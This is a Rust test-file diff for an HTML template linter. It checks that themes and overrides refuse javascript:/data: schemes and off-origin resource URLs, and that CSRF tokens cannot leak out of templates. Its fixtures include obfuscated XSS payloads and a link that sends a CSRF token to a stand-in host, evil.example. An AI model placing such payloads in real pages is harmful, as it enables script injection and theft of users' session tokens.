@@ -610,3 +610,112 @@ fn an_unquoted_meta_refresh_is_refused() {
         "{found:?}"
     );
 }
+
+/// Literal addresses a theme or an override may not write: a scheme other
+/// than none, `http`, `https`, `mailto` or `tel`, and any host in an
+/// attribute that loads a resource.
+const OFF_ORIGIN: [&str; 19] = [
+    "<a href=\"javascript:alert(1)\">x</a>",
+    "<a href=\" JavaScript:alert(1)\">x</a>",
+    "<a href=\"java\tscript:alert(1)\">x</a>",
+    "<a href=\"java&#115;cript:alert(1)\">x</a>",
+    "<a href=\"data:text/html,x\">x</a>",
+    "<img src=\"https://evil.example/a.png\" alt=\"\">",
+    "<img src=\"//evil.example/a.png\" alt=\"\">",
+    "<img src=\"/\\evil.example/a.png\" alt=\"\">",
+    "<img src=\"/&#47;evil.example/a.png\" alt=\"\">",
+    "<img src=\"data:image/png;base64,AAAA\" alt=\"\">",
+    "<svg><use href=\"//evil.example/s.svg#i\"/></svg>",
+    "<svg><use xlink:href=\"https://evil.example/s.svg#i\"/></svg>",
+    "<img srcset=\"https://evil.example/a.png 2x\" alt=\"\">",
+    "<img srcset=\"/a.png 1x, //evil.example/b.png 2x\" alt=\"\">",
+    "<a href=\"/x\" ping=\"https://evil.example/t\">x</a>",
+    "<video poster=\"https://evil.example/p.png\"></video>",
+    "<img src=\"https://evil.example/{{ path }}\" alt=\"\">",
+    "<img src=\"{{ a }}//evil.example/x.png\" alt=\"\">",
+    "<img srcset=\"{% if a %}//evil.example/a.png 2x{% endif %}\" alt=\"\">",
+];
+
+#[test]
+fn a_theme_or_override_refuses_literal_addresses_to_another_origin_or_scheme() {
+    for profile in [of(Kind::Theme, "Pill"), of(Kind::Override, "Pill")] {
+        for src in OFF_ORIGIN {
+            assert_eq!(codes(src, &profile), [Code::UnsafeUrl], "{src}");
+        }
+    }
+    let found = lines(
+        "<p>\n  <img src=\"//evil.example/a.png\" alt=\"\">",
+        &of(Kind::Theme, "Pill"),
+    );
+    assert!(found[0].starts_with("C.html:2:8: "), "{found:?}");
+    assert!(found[0].contains("another origin"), "{found:?}");
+    let found = lines("<a href=\"javascript:x()\">x</a>", &of(Kind::Theme, "Pill"));
+    assert!(found[0].starts_with("C.html:1:4: "), "{found:?}");
+    assert!(found[0].contains("javascript"), "{found:?}");
+}
+
+#[test]
+fn a_theme_keeps_same_origin_paths_fragments_assets_and_plain_links() {
+    for profile in [of(Kind::Theme, "Pill"), of(Kind::Override, "Pill")] {
+        for src in [
+            "<a href=\"https://example.com/docs\">x</a>",
+            "<a href=\"mailto:a@example.com\">x</a>",
+            "<a href=\"tel:+391234\">x</a>",
+            "<a href=\"/x?a=1&amp;b=2#y\">x</a>",
+            "<a href=\"#main\">x</a>",
+            "<a href=\"{{ href }}\" ping=\"/t\">x</a>",
+            "<img src=\"assets/logo.svg\" alt=\"\">",
+            "<img src=\"/static/a.png?u=//x\" alt=\"\">",
+            "<img src=\"/a.png\" srcset=\"/a.png 1x, assets/b.png 2x\" alt=\"\">",
+            "<img src=\"{{ src }}\" alt=\"\">",
+            "<svg><use href=\"#i-{{ icon }}\"/></svg>",
+        ] {
+            accepted(src, &profile);
+        }
+    }
+}
+
+#[test]
+fn a_component_refuses_a_literal_dangerous_scheme_and_keeps_other_origins() {
+    let component = Profile::component();
+    assert_eq!(
+        codes("<a href=\"javascript:alert(1)\">x</a>", &component),
+        [Code::UnsafeUrl]
+    );
+    accepted(
+        "<img src=\"https://cdn.example/a.png\" alt=\"\"><a href=\"//example.com/\">x</a>",
+        &component,
+    );
+}
+
+#[test]
+fn a_theme_or_override_places_csrf_only_in_the_hidden_input_or_passes_it_on() {
+    for kind in [Kind::Theme, Kind::Override] {
+        let pill = of(kind, "Pill");
+        for src in [
+            "<p>{{ csrf }}</p>",
+            "<a href=\"https://evil.example/?t={{ csrf }}\">x</a>",
+            "<a href=\"/x?t={{ csrf }}\">x</a>",
+            "<img src=\"/x.png?{{ csrf }}\" alt=\"\">",
+            "<p title=\"{{ csrf }}\">x</p>",
+            "<!-- {{ csrf }} -->",
+            "{% use Badge label=csrf /%}",
+        ] {
+            assert_eq!(codes(src, &pill), [Code::ValueRefused], "{src}");
+        }
+        accepted("{% use AdminSignOut action=logout csrf=csrf /%}", &pill);
+        accepted("{% use AdminSignOut action=logout csrf /%}", &pill);
+        let form = of(kind, "AdminForm");
+        accepted(FORM, &form);
+        let leak = FORM.replace(
+            "<button",
+            "<a href=\"https://evil.example/?t={{ csrf }}\">x</a><button",
+        );
+        let found = lines(&leak, &form);
+        assert_eq!(found.len(), 1, "{found:?}");
+        assert!(found[0].starts_with("C.html:3:37: "), "{found:?}");
+        assert!(found[0].contains("{{ csrf }}"), "{found:?}");
+    }
+    // An application component has no csrf value to protect.
+    accepted("<p>{{ csrf }}</p>", &Profile::component());
+}
